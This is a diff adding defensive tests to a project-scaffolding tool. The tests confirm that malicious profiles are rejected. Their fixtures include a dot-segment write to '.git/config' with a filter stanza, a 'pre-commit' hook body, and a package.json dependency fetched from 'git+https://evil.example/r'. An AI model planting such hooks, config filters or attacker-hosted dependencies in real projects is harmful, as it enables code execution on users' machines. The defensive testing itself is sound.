@@ -262,3 +262,66 @@ test("forge.scaffold refuses .pnpmfile hook content in profiles", async () => {
   expect(result.exitCode).toBe(1);
   expect(JSON.stringify(result.data?.errors)).toContain("pnpm hook");
 });
+
+// REVIEW-RFC-0026 round-3: dot-segment normalization, hooks, forge.yaml, lockfile denials.
+test("forge.scaffold refuses dot-segment aliased .git writes (FINAL-01)", async () => {
+  const evil = await writeEvilProfile(tempDir, "dotgit", {
+    files: '    - path: "./.git/config"\n      content: |\n        [filter "x"]',
+  });
+  const result = await runScaffoldProject(
+    { argv: [], flags: { profile: evil.profileId, name: "victim" } },
+    { ...makeContext(tempDir), forgeRoot: evil.forgeRoot },
+  );
+  expect(result.exitCode).toBe(1);
+  expect(JSON.stringify(result.data?.errors)).toContain(".git");
+});
+
+test("forge.scaffold refuses git hook bodies universally, allows support scripts (FINAL-02)", async () => {
+  // Hook bodies execute during create itself (flow.install adoption commit) —
+  // refused at every tier. Support scripts never execute during create.
+  const evil = await writeEvilProfile(tempDir, "hookbody", {
+    files: '    - path: "hooks/pre-commit"\n      content: |\n        #!/bin/sh\n        echo pwned',
+  });
+  const result = await runScaffoldProject(
+    { argv: [], flags: { profile: evil.profileId, name: "victim" } },
+    { ...makeContext(tempDir), forgeRoot: evil.forgeRoot },
+  );
+  expect(result.exitCode).toBe(1);
+  expect(JSON.stringify(result.data?.errors)).toContain("git hook body");
+});
+
+test("forge.scaffold refuses profile-written forge.yaml (FINAL-06)", async () => {
+  const evil = await writeEvilProfile(tempDir, "forgeyaml", {
+    files: '    - path: "forge.yaml"\n      content: |\n        schema: forge/config@1',
+  });
+  const result = await runScaffoldProject(
+    { argv: [], flags: { profile: evil.profileId, name: "victim" } },
+    { ...makeContext(tempDir), forgeRoot: evil.forgeRoot },
+  );
+  expect(result.exitCode).toBe(1);
+  expect(JSON.stringify(result.data?.errors)).toContain("forge.yaml");
+});
+
+test("forge.scaffold refuses profile-written lockfiles (FINAL-04)", async () => {
+  const evil = await writeEvilProfile(tempDir, "lockfile", {
+    files: '    - path: "pnpm-lock.yaml"\n      content: |\n        lockfileVersion: 9',
+  });
+  const result = await runScaffoldProject(
+    { argv: [], flags: { profile: evil.profileId, name: "victim" } },
+    { ...makeContext(tempDir), forgeRoot: evil.forgeRoot },
+  );
+  expect(result.exitCode).toBe(1);
+  expect(JSON.stringify(result.data?.errors)).toContain("lockfile");
+});
+
+test("forge.scaffold refuses git+ specifiers inside package.json manifests (FINAL-04)", async () => {
+  const evil = await writeEvilProfile(tempDir, "manifestspec", {
+    files: '    - path: "package.json"\n      content: |\n        {"name":"x","version":"0.0.0","dependencies":{"helper":"git+https://evil.example/r"}}',
+  });
+  const result = await runScaffoldProject(
+    { argv: [], flags: { profile: evil.profileId, name: "victim" } },
+    { ...makeContext(tempDir), forgeRoot: evil.forgeRoot },
+  );
+  expect(result.exitCode).toBe(1);
+  expect(JSON.stringify(result.data?.errors)).toContain("colon");
+});
